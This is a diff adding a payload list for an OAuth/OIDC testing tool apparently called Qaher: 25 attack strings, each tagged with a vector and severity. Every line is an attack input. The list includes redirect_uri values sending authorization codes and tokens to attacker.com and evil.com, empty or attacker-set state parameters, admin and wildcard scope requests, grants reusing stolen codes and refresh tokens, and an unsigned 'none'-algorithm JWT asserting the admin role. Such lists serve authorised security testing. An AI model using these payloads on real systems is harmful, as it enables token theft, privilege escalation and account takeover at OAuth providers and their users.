@@ -1,0 +1,43 @@
+# ======================================================
+# OAuth Bypass Payloads - OAuth/OIDC Security Testing
+# Description: CSRF, redirect_uri bypass, token hijack, scope escalation, grant type confusion
+# Count: 25 payloads
+# Usage: qaher -target URL -payload payloads/oauth_bypass.txt -type oauth
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|attack|vector|severity
+
+# ========== Redirect URI Bypass (5) ==========
+redirect_uri=https://attacker.com|redirect_uri|open_redirect|critical
+redirect_uri=https://target.com.evil.com|redirect_uri|subdomain_trick|critical
+redirect_uri=https://evil.com/@target.com|redirect_uri|url_parsing|critical
+redirect_uri=https://target.com/../evil.com|redirect_uri|path_traversal|critical
+redirect_uri=https://target.com//evil.com|redirect_uri|double_slash|critical
+
+# ========== CSRF / State Bypass (5) ==========
+state=|csrf|empty_state|high
+state=attacker_provided_state|csrf|predictable_state|high
+response_type=token|csrf|implicit_grant|critical
+response_type=id_token|csrf|hybrid_grant|critical
+response_type=code id_token token|csrf|token_leak|critical
+
+# ========== Scope Escalation (5) ==========
+scope=admin|scope_escalation|admin|critical
+scope=*|scope_escalation|wildcard|critical
+scope=openid%20profile%20email%20admin%20user_admin|scope_escalation|all_scopes|critical
+scope=write|scope_escalation|write|high
+scope=delete|scope_escalation|delete|high
+
+# ========== Grant Type Confusion (5) ==========
+grant_type=authorization_code&code=STOLEN_CODE|grant_type|code_auth|critical
+grant_type=client_credentials&client_id=trusted_client|grant_type|client_creds|critical
+grant_type=password&username=admin&password=test|grant_type|password_grant|critical
+grant_type=refresh_token&refresh_token=STOLEN_TOKEN|grant_type|refresh_abuse|critical
+grant_type=urn:ietf:params:oauth:grant-type:token-exchange|grant_type|token_exchange|critical
+
+# ========== Token Handling (5) ==========
+access_token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9.|token|none_alg_token|critical
+id_token_hint=STOLEN_ID_TOKEN|token|id_token|high
+token=test|token|invalid_token|medium
+client_id=000000000000-xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx.apps.googleusercontent.com|client|known_client|medium
+response_mode=form_post&redirect_uri=https://attacker.com|response|form_post|critical
